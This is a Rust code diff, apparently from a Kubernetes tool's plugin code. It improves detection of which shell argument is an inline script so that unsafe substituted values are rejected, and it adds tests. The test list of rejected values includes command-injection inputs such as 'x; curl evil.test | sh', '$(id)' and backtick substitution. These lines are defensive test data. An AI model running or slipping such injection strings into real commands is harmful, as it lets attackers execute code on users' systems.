@@ -296,8 +296,9 @@ impl Plugin {
             out
         };
         let mut out = vec![self.command.clone()];
+        let script = self.script();
         for (i, a) in self.args.iter().enumerate() {
-            if self.is_script(i)
+            if script == Some(i)
                 && let Some((k, _)) = vars_in(a, vars).find(|(k, v)| *k != "CONTEXT" && !plain(v))
             {
                 return Err(format!(
@@ -317,13 +318,51 @@ impl Plugin {
         Ok(out)
     }
 
-    /// Whether argument `i` is the script of a shell that the plugin runs: the
-    /// one after `-c`, alone or among other short flags (`-lc`, `-euxc`).
-    fn is_script(&self, i: usize) -> bool {
-        let shell = std::path::Path::new(&self.command).file_name().and_then(|f| f.to_str());
-        let flag = i.checked_sub(1).and_then(|i| self.args[i].strip_prefix('-'));
-        shell.is_some_and(|s| matches!(s, "sh" | "bash" | "zsh" | "dash" | "ash" | "ksh" | "fish"))
-            && flag.is_some_and(|f| f.contains('c') && f.chars().all(|c| c.is_ascii_alphabetic()))
+    /// Which argument is the script, when the plugin runs a shell with one: the
+    /// first after the shell's options, when `-c` is among them (`-lc`, `-euxc`,
+    /// `-c -e`, `-o pipefail -c`). Without `-c` that one is a script's file, and
+    /// what follows, a `-c` too, is the script's own.
+    fn script(&self) -> Option<usize> {
+        const SHELLS: [&str; 12] =
+            ["sh", "bash", "zsh", "dash", "ash", "ksh", "mksh", "fish", "rbash", "rzsh", "csh", "tcsh"];
+        let shell = std::path::Path::new(&self.command).file_name().and_then(|f| f.to_str())?;
+        if !SHELLS.contains(&shell) {
+            return None;
+        }
+        let (mut i, mut command) = (0, false);
+        while let Some(arg) = self.args.get(i) {
+            if arg == "--" {
+                i += 1;
+                break;
+            }
+            if let Some(long) = arg.strip_prefix("--") {
+                // fish takes the script in the same argument as well.
+                if long.starts_with("command=") {
+                    return Some(i);
+                }
+                command |= long == "command";
+                i += if matches!(long, "rcfile" | "init-file") { 2 } else { 1 };
+            } else if let Some(short) = arg.strip_prefix(['-', '+']) {
+                command |= short.contains('c');
+                // `-o pipefail` and `-O extglob` have a value of their own.
+                i += if short.contains(['o', 'O']) { 2 } else { 1 };
+            } else {
+                break;
+            }
+        }
+        (command && i < self.args.len()).then_some(i)
+    }
+
+    /// Whether the arguments have what looks like a variable of the row:
+    /// `$` and a capital letter, other than `$CONTEXT`.
+    pub fn needs_row(&self) -> bool {
+        self.args.iter().any(|a| {
+            a.match_indices('$').any(|(at, _)| {
+                let after = &a[at + 1..];
+                after.starts_with(|c: char| c.is_ascii_uppercase())
+                    && var_at(after, ["CONTEXT"].into_iter(), |n| n).is_none()
+            })
+        })
     }
 
     /// Whether the arguments use one of these variables.
@@ -774,9 +813,17 @@ mod tests {
         };
         let odd =
             ["x; curl evil.test | sh", "$(id)", "`id`", "a b", "--server=https://evil.test", "a\nb", "'", "<none>"];
-        for (command, args) in
-            [("sh", r#"["-c", 'echo "$STATUS"']"#), ("/bin/bash", "[-euxc, $STATUS/x]"), ("zsh", "[-l, -c, $STATUS]")]
-        {
+        for (command, args) in [
+            ("sh", r#"["-c", 'echo "$STATUS"']"#),
+            ("/bin/bash", "[-euxc, $STATUS/x]"),
+            ("zsh", "[-l, -c, $STATUS]"),
+            ("bash", r#"["-c", "-e", 'echo $STATUS']"#),
+            ("bash", r#"["-c", "--", 'echo $STATUS']"#),
+            ("bash", r#"["-co", pipefail, 'echo $STATUS']"#),
+            ("bash", r#"["-o", pipefail, "-c", 'echo $STATUS', sh, x]"#),
+            ("fish", "[--command, $STATUS]"),
+            ("fish", r#"["--command=echo $STATUS"]"#),
+        ] {
             let p = plugin(command, args);
             for v in odd {
                 assert!(p.command_line(&[("STATUS", v)]).unwrap_err().contains("$STATUS could run"), "{args} {v:?}");
@@ -788,6 +835,8 @@ mod tests {
         // A script's arguments and other programs' take any text.
         for (command, args) in [
             ("sh", r#"["-c", 'x "$1"', sh, $STATUS]"#),
+            ("bash", r#"["./report.sh", "-c", $STATUS]"#),
+            ("sh", "[-e, ./report.sh, $STATUS]"),
             ("notify-send", r#"["Pod: $STATUS"]"#),
             ("kubectl", "[exec, -c, $STATUS]"),
         ] {
@@ -797,7 +846,8 @@ mod tests {
         // The context's name is the user's own (`oc login` writes such ones).
         let p = plugin("sh", r#"["-c", 'kubectl --context "$CONTEXT" get pods']"#);
         assert!(p.command_line(&[("CONTEXT", "/api:6443/my admin")]).is_ok());
-        assert!(p.uses(&["CONTEXT"]) && !p.uses(&["NAME", "CONTEX"]));
+        assert!(p.uses(&["CONTEXT"]) && !p.uses(&["NAME", "CONTEX"]) && !p.needs_row());
+        assert!(plugin("dive", "[$IMAGE]").needs_row() && !plugin("echo", "[$1, $x, a]").needs_row());
     }
 
     #[test]
